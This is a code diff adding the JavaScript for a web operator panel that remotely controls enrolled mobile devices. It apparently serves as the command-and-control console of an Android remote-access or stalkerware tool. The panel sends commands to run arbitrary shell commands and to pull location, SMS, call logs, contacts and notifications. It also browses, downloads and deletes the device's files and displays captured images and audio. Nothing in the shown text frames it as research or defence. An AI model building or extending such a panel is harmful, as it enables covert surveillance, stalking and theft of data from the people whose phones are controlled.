+    function triggerAction(action, args = {}) {
+      sendCommand(action, args);
+    }
+
+    function triggerPing() { sendCommand("ping"); }
+    function triggerInfo() { sendCommand("info"); }
+    function triggerLocation() {
+      sendCommand("location");
+      switchTab("location");
+    }
+
+    function openTerminalCommand(cmd) {
+      switchTab("terminal");
+      document.getElementById("term-input").value = cmd;
+      sendTermCmd();
+    }
+
+    function handleTermKey(e) {
+      if (e.key === "Enter") {
+        sendTermCmd();
+      }
+    }
+
+    async function sendTermCmd() {
+      const input = document.getElementById("term-input");
+      const cmd = input.value.trim();
+      if (!cmd) return;
+      input.value = "";
+      const log = document.getElementById("terminal-log");
+      log.innerText += `\n$ ${cmd}\n`;
+      log.scrollTop = log.scrollHeight;
+      await sendCommand("exec", { cmd });
+    }
+
+    function clearTerminal() {
+      document.getElementById("terminal-log").innerText = "Terminal buffer cleared.\n";
+    }
+
+    function exploreFiles() {
+      const p = document.getElementById("file-path-input").value.trim() || "/sdcard";
+      const dev = devices.find(x => x.code === activeCode);
+      if (dev && !dev.online) {
+        document.getElementById("file-tree").innerHTML = `<div style="padding:20px; color:var(--warning);">⚠️ Device is offline. Queued ${escapeHtml(p)} — waiting for device to reconnect...</div>`;
+      } else {
+        document.getElementById("file-tree").innerHTML = `<div style="padding:20px; text-align:center; color:var(--text-muted);">Loading ${escapeHtml(p)}...</div>`;
+      }
+      sendCommand("file_list", { path: p });
+      switchTab("files");
+    }
+
+    function clearLiveFeed() {
+      document.getElementById("stream-feed").innerHTML = '<div style="color:var(--text-muted); font-size:12px; padding:10px;">Feed cleared.</div>';
+    }
+
+    async function refreshData() {
+      if (!activeCode) return;
+      const [resList, binList] = await Promise.all([
+        api(`/op/results?code=${encodeURIComponent(activeCode)}`),
+        api(`/op/bins?code=${encodeURIComponent(activeCode)}`)
+      ]);
+
+      if (resList) processResults(resList);
+      if (binList) processBins(binList);
+    }
+
+    function processResults(results) {
+      const feed = document.getElementById("stream-feed");
+      let newItems = [];
+
+      results.forEach(r => {
+        if (seenResults.has(r.id)) return;
+        seenResults.add(r.id);
+
+        let parsed = null;
+        try {
+          parsed = JSON.parse(atob(r.b64));
+        } catch (e) {
+          parsed = { raw: atob(r.b64) };
+        }
+        newItems.push({ r, parsed });
+
+        // Contextual UI dispatch (only for newly arrived results!)
+        if (parsed) {
+          if (parsed.stdout !== undefined || parsed.stderr !== undefined) {
+            // Shell output
+            const term = document.getElementById("terminal-log");
+            if (!term.innerText.includes(`[cmd ${r.id}]`)) {
+              term.innerText += `\n[cmd ${r.id}] -> Exit Code: ${parsed.code}\n${parsed.stdout || ''}${parsed.stderr || ''}\n`;
+              term.scrollTop = term.scrollHeight;
+            }
+          }
+          if (parsed.action === "location" && parsed.ok) {
+            renderLocation(parsed);
+          }
+          if (parsed.action === "sms" && parsed.sms) {
+            renderSms(parsed.sms);
+          }
+          if (parsed.action === "call" && parsed.calls) {
+            renderCalls(parsed.calls, parsed.offset || 0);
+          }
+          if (parsed.action === "contacts" && parsed.contacts) {
+            renderContacts(parsed.contacts, parsed.offset || 0);
+          }
+          if (parsed.action === "notifications" && parsed.notifications) {
+            renderNotifs(parsed.notifications);
+          }
+          if (parsed.action === "screenshot" && parsed.ok === false) {
+            const ms = document.getElementById("media-status");
+            ms.innerText = "Screenshot: " + (parsed.error || "failed");
+            ms.style.display = "block";
+          }
+          if (parsed.items && Array.isArray(parsed.items)) {
+            renderFiles(parsed.items, parsed.path);
+          }
+          if (parsed.ok === false && parsed.error && document.getElementById("tab-files").classList.contains("active")) {
+            const ft = document.getElementById("file-tree");
+            if (ft.innerText.includes("Loading ")) {
+              ft.innerHTML = `<div style="padding:20px; color:var(--danger);">❌ ${escapeHtml(parsed.error)} <button class="ghost btn-sm" style="margin-left:10px;" onclick="goUpDir()">⬆ Go Back</button></div>`;
+            }
+          }
+          if (parsed.path && parsed.b64 && !seenResults.has("dl_" + r.id)) {
+            seenResults.add("dl_" + r.id);
+            const mode = pendingFileMode[parsed.path] || "download";
+            delete pendingFileMode[parsed.path];
+            if (mode === "preview") {
+              openFilePreview(parsed.path, parsed.b64);
+            } else {
+              triggerBrowserDownload(parsed.path, parsed.b64);
+            }
+          }
+        }
+      });
+
+      if (newItems.length > 0) {
+        const streamHtml = results.slice(0, 30).map(item => {
+          let pretty = "";
+          try {
+            pretty = JSON.stringify(JSON.parse(atob(item.b64)), null, 2);
+          } catch (e) {
+            pretty = atob(item.b64);
+          }
+          const t = new Date(item.ts * 1000).toLocaleTimeString();
+          return `
+            <div class="feed-item">
+              <div class="feed-header">
+                <span class="feed-tag">${item.id}</span>
+                <span>${t}</span>
+              </div>
+              <div class="feed-body">${escapeHtml(pretty)}</div>
+            </div>
+          `;
+        }).join("");
+        feed.innerHTML = streamHtml;
+      }
+    }
+
+    function renderLocation(loc) {
+      const g = document.getElementById("geo-display");
+      const mapsUrl = `https://www.google.com/maps/search/?api=1&query=${loc.lat},${loc.lon}`;
+      const osmUrl = `https://www.openstreetmap.org/?mlat=${loc.lat}&mlon=${loc.lon}#map=16/${loc.lat}/${loc.lon}`;
+      g.innerHTML = `
+        <div class="geo-coords">📍 ${loc.lat.toFixed(6)}, ${loc.lon.toFixed(6)}</div>
+        <p style="color:var(--text-muted); font-size:13px; margin-bottom:12px;">Accuracy: ±${loc.accuracy}m · Provider: ${loc.provider} · Fix Time: ${new Date(loc.time).toLocaleString()}</p>
+        <div style="display:flex; gap:10px;">
+          <a href="${mapsUrl}" target="_blank"><button class="success btn-sm">🗺 Open in Google Maps</button></a>
+          <a href="${osmUrl}" target="_blank"><button class="ghost btn-sm">🌍 Open in OpenStreetMap</button></a>
+        </div>
+      `;
+    }
+
+    function renderSms(smsList) {
+      document.getElementById("sms-count").innerText = smsList ? smsList.length : 0;
+      const tb = document.getElementById("sms-rows");
+      if (!smsList || smsList.length === 0) {
+        tb.innerHTML = '<tr><td colspan="3" style="text-align:center; color:var(--text-muted); padding:20px;">No messages found in device inbox.</td></tr>';
+        return;
+      }
+      tb.innerHTML = smsList.map(s => {
+        const dateStr = s.ts ? new Date(s.ts).toLocaleString() : 'N/A';
+        return `
+          <tr>
+            <td class="sms-from">${escapeHtml(s.from || 'Unknown')}</td>
+            <td class="sms-body">${escapeHtml(s.body || '')}</td>
+            <td class="sms-date">${dateStr}</td>
+          </tr>
+        `;
+      }).join("");
+    }
+
+    function renderCalls(calls, offset) {
+      const tb = document.getElementById("calls-rows");
+      if (!calls || !calls.length) {
+        if (offset === 0) {
+          document.getElementById("calls-count").innerText = "0";
+          tb.innerHTML = '<tr><td colspan="4" style="text-align:center; color:var(--text-muted); padding:20px;">No calls found.</td></tr>';
+        } else {
+          showToast("No more calls to load.");
+        }
+        return;
+      }
+      const rowsHtml = calls.map(c => `
+        <tr>
+          <td class="sms-from">${escapeHtml(c.name || c.number || 'Unknown')}<br><span style="color:var(--text-muted);font-size:11px;">${escapeHtml(c.number || '')}</span></td>
+          <td>${escapeHtml(c.type || '')}</td>
+          <td>${c.duration_s || 0}s</td>
+          <td class="sms-date">${c.ts ? new Date(c.ts).toLocaleString() : 'N/A'}</td>
+        </tr>
+      `).join("");
+      if (offset > 0) {
+        tb.insertAdjacentHTML("beforeend", rowsHtml);
+      } else {
+        tb.innerHTML = rowsHtml;
+      }
+      callsOffset = offset + calls.length;
+      document.getElementById("calls-count").innerText = tb.querySelectorAll("tr").length;
+    }
+
+    function renderContacts(contacts, offset) {
+      const tb = document.getElementById("contacts-rows");
+      if (!contacts || !contacts.length) {
+        if (offset === 0) {
+          document.getElementById("contacts-count").innerText = "0";
+          tb.innerHTML = '<tr><td colspan="2" style="text-align:center; color:var(--text-muted); padding:20px;">No contacts found.</td></tr>';
+        } else {
+          showToast("No more contacts to load.");
+        }
+        return;
+      }
+      const rowsHtml = contacts.map(c => `
+        <tr>
+          <td class="sms-from">${escapeHtml(c.name || 'Unnamed')}</td>
+          <td style="font-family:var(--font-mono);">${escapeHtml(c.number || '')}</td>
+        </tr>
+      `).join("");
+      if (offset > 0) {
+        tb.insertAdjacentHTML("beforeend", rowsHtml);
+      } else {
+        tb.innerHTML = rowsHtml;
+      }
+      contactsOffset = offset + contacts.length;
+      document.getElementById("contacts-count").innerText = tb.querySelectorAll("tr").length;
+    }
+
+    function renderNotifs(notifs) {
+      const tb = document.getElementById("notifs-rows");
+      if (!notifs || !notifs.length) {
+        tb.innerHTML = '<tr><td colspan="4" style="text-align:center; color:var(--text-muted); padding:20px;">No notifications logged.</td></tr>';
+        return;
+      }
+      tb.innerHTML = notifs.map(n => `
+        <tr>
+          <td class="sms-from">${escapeHtml(n.pkg || '')}</td>
+          <td style="font-weight:600;">${escapeHtml(n.title || '')}</td>
+          <td class="sms-body">${escapeHtml(n.text || '')}</td>
+          <td class="sms-date">${n.ts ? new Date(n.ts).toLocaleString() : 'N/A'}</td>
+        </tr>
+      `).join("");
+    }
+
+    function goUpDir() {
+      const inp = document.getElementById("file-path-input");
+      let p = inp.value.trim() || "/sdcard";
+      if (p.length > 1 && p.endsWith("/")) p = p.slice(0, -1);
+      const idx = p.lastIndexOf("/");
+      inp.value = idx <= 0 ? "/" : p.slice(0, idx);
+      exploreFiles();
+    }
+
+    let pendingFileMode = {};
+    let currentPreviewUrl = null;
+
+    function guessMime(path) {
+      const ext = (path.split(".").pop() || "").toLowerCase();
+      const map = {
+        jpg: "image/jpeg", jpeg: "image/jpeg", png: "image/png", gif: "image/gif", webp: "image/webp", svg: "image/svg+xml",
+        mp4: "video/mp4", webm: "video/webm", mov: "video/quicktime",
+        m4a: "audio/mp4", mp3: "audio/mpeg", wav: "audio/wav", ogg: "audio/ogg",
+        pdf: "application/pdf",
+        txt: "text/plain", json: "application/json", log: "text/plain", xml: "text/xml", md: "text/plain", sh: "text/plain", csv: "text/csv"
+      };
+      return map[ext] || "application/octet-stream";
+    }
+
+    function openFilePreview(path, b64) {
+      try {
+        if (currentPreviewUrl) URL.revokeObjectURL(currentPreviewUrl);
+        const mime = guessMime(path);
+        const binStr = atob(b64);
+        const bytes = new Uint8Array(binStr.length);
+        for (let i = 0; i < binStr.length; i++) bytes[i] = binStr.charCodeAt(i);
+        const blob = new Blob([bytes], { type: mime });
+        currentPreviewUrl = URL.createObjectURL(blob);
+
+        const name = path.split("/").pop() || "file";
+        document.getElementById("preview-title").innerText = name + " (" + Math.round(bytes.length / 1024) + " KB)";
+        const dl = document.getElementById("preview-dl");
+        dl.href = currentPreviewUrl;
+        dl.download = name;
+        document.getElementById("preview-newtab").onclick = () => window.open(currentPreviewUrl, "_blank");
+
+        const body = document.getElementById("preview-body");
+        if (mime.startsWith("image/")) {
+          body.innerHTML = `<img src="${currentPreviewUrl}" style="max-width:100%; max-height:70vh; border-radius:6px;">`;
+        } else if (mime.startsWith("video/")) {
+          body.innerHTML = `<video controls autoplay style="max-width:100%; max-height:70vh; border-radius:6px;" src="${currentPreviewUrl}"></video>`;
+        } else if (mime.startsWith("audio/")) {
+          body.innerHTML = `<div style="padding:30px;"><audio controls autoplay style="width:100%;" src="${currentPreviewUrl}"></audio></div>`;
+        } else if (mime === "application/pdf") {
+          body.innerHTML = `<iframe src="${currentPreviewUrl}" style="width:100%; height:70vh; border:none; border-radius:6px;"></iframe>`;
+        } else if (mime.startsWith("text/") || mime === "application/json") {
+          const text = new TextDecoder("utf-8", { fatal: false }).decode(bytes);
+          body.innerHTML = `<pre style="text-align:left; white-space:pre-wrap; word-break:break-word; font-family:var(--font-mono); font-size:12px; color:#e2e8f0; margin:0;">${escapeHtml(text)}</pre>`;
+        } else {
+          body.innerHTML = `<div style="padding:30px; color:var(--text-muted);">Binary file (${bytes.length} bytes). Click <b>Open in New Tab</b> or <b>Download</b> above.</div>`;
+        }
+        document.getElementById("preview-modal").classList.add("open");
+      } catch (e) {
+        showToast("Preview failed: " + e.message);
+      }
+    }
+
+    function closePreview() {
+      document.getElementById("preview-modal").classList.remove("open");
+      document.getElementById("preview-body").innerHTML = "";
+    }
+
+    function triggerBrowserDownload(path, b64) {
+      try {
+        const binStr = atob(b64);
+        const bytes = new Uint8Array(binStr.length);
+        for (let i = 0; i < binStr.length; i++) bytes[i] = binStr.charCodeAt(i);
+        const blob = new Blob([bytes]);
+        const url = URL.createObjectURL(blob);
+        const a = document.createElement("a");
+        a.href = url;
+        a.download = path.split("/").pop() || "download.bin";
+        document.body.appendChild(a);
+        a.click();
+        a.remove();
+        setTimeout(() => URL.revokeObjectURL(url), 5000);
+        showToast("Downloaded " + a.download);
+      } catch (e) {
+        showToast("Download decode failed: " + e.message);
+      }
+    }
+
+    function deleteFile(path) {
+      if (!confirm("Delete " + path + "?")) return;
+      sendCommand("file_delete", { path });
+      setTimeout(exploreFiles, 1000);
+    }
+
+    function renderFiles(items, currentPath) {
+      const ft = document.getElementById("file-tree");
+      if (currentPath) {
+        document.getElementById("file-path-input").value = currentPath;
+      }
+      if (!items || items.length === 0) {
+        ft.innerHTML = '<div style="padding:15px; color:var(--text-muted);">Empty directory</div>';
+        return;
+      }
+      const sorted = [...items].sort((a, b) => {
+        if (a.dir !== b.dir) return a.dir ? -1 : 1;
+        return (a.name || "").localeCompare(b.name || "");
+      });
+      ft.innerHTML = sorted.map(f => {
+        const fullPath = (currentPath.endsWith('/') ? currentPath : currentPath + '/') + f.name;
+        if (f.dir) {
+          return `
+            <div class="file-item" data-path="${escapeHtml(fullPath)}" onclick="browseTo(this.dataset.path)">
+              <span class="file-icon">📁</span>
+              <span class="file-name">${escapeHtml(f.name)}/</span>
+              <span style="color:var(--text-muted); font-size:11px;">Directory</span>
+            </div>
+          `;
+        } else {
+          return `
+            <div class="file-item" data-path="${escapeHtml(fullPath)}">
+              <span class="file-icon">📄</span>
+              <span class="file-name">${escapeHtml(f.name)}</span>
+              <div class="file-actions">
+                <button class="ghost btn-sm" onclick="event.stopPropagation(); previewFile(this.closest('.file-item').dataset.path)">👁 Preview</button>
+                <button class="ghost btn-sm" onclick="event.stopPropagation(); downloadFile(this.closest('.file-item').dataset.path)">Download</button>
+                <button class="danger btn-sm" onclick="event.stopPropagation(); deleteFile(this.closest('.file-item').dataset.path)">Delete</button>
+              </div>
+            </div>
+          `;
+        }
+      }).join("");
+    }
+
+    function browseTo(path) {
+      document.getElementById("file-path-input").value = path;
+      exploreFiles();
+    }
+
+    function previewFile(path) {
+      pendingFileMode[path] = "preview";
+      sendCommand("file_read", { path });
+      showToast("Loading preview: " + path.split("/").pop());
+    }
+
+    function downloadFile(path) {
+      pendingFileMode[path] = "download";
+      sendCommand("file_read", { path });
+      showToast("Fetching file content: " + path);
+    }
+
+    function processBins(bins) {
+      const binKey = activeCode + ":" + (bins ? bins.map(b => b.id).join(",") : "");
+      if (binKey === lastBinKey) return;
+      lastBinKey = binKey;
+
+      const mg = document.getElementById("media-grid");
+      if (!bins || bins.length === 0) {
+        mg.innerHTML = '<div style="color:var(--text-muted); font-size:12px; padding:10px;">No captures yet.</div>';
+        return;
+      }
+      mg.innerHTML = bins.map(b => {
+        const meta = b.meta || {};
+        const url = `/op/bin?code=${encodeURIComponent(activeCode)}&id=${encodeURIComponent(b.id)}`;
+        const isImg = (meta.mime && meta.mime.startsWith('image/')) || (meta.name && meta.name.match(/\.(jpg|jpeg|png)$/i));
+        const isAud = (meta.mime && meta.mime.startsWith('audio/')) || (meta.name && meta.name.match(/\.(m4a|mp3|wav)$/i));
+        return `
+          <div class="media-card">
+            ${isImg ? `<img src="${url}" loading="lazy" onclick="window.open('${url}','_blank')">`
+            : isAud ? `<div style="padding:20px; background:#070a12;"><audio controls style="width:100%;" src="${url}"></audio></div>`
+              : '<div style="height:120px; display:flex; align-items:center; justify-content:center; font-size:32px;">💾</div>'}
+            <div class="media-info">
+              <div class="media-name">${escapeHtml(meta.name || b.id)}</div>
+              <div style="color:var(--text-muted); font-size:11px; margin-bottom:8px;">${Math.round(b.len / 1024)} KB · ${new Date(b.ts * 1000).toLocaleTimeString()}</div>
+              <a href="${url}" download="${escapeHtml(meta.name || b.id)}">
+                <button class="ghost btn-sm" style="width:100%; justify-content:center;">⬇ Download File</button>
+              </a>
+            </div>
+          </div>
+        `;
+      }).join("");
+    }
+
+    function escapeHtml(s) {
+      return (s + "").replace(/[&<>"']/g, m => ({
+        "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;"
+      }[m]));
+    }
+
+    function refreshAll() {
+      refreshDevices();
+      refreshData();
+    }
+
+    // Auto polling every 3 seconds
+    setInterval(refreshAll, 3000);
+    refreshAll();
+  </script>
+</body>
+
+</html>
